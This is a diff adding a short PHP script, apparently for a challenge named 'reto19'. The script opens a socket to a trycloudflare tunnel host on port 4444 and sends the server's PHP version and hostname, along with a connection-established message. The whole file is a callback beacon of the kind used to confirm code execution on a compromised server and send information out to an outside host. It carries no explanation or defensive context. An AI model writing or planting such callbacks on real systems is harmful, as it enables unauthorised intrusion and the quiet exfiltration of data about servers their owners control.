@@ -1,0 +1,17 @@
+<?php
+
+$host = "https://wide-initiative-mrna-come.trycloudflare.com";
+$port = 4444;
+
+$sock = fsockopen($host, $port, $errno, $errstr, 10);
+
+if (!$sock) {
+    die("Error de conexión: $errstr ($errno)\n");
+}
+
+fwrite($sock, "Conexión establecida desde reto19\n");
+fwrite($sock, "PHP: " . PHP_VERSION . "\n");
+fwrite($sock, "Host: " . gethostname() . "\n");
+
+fclose($sock);
+?>
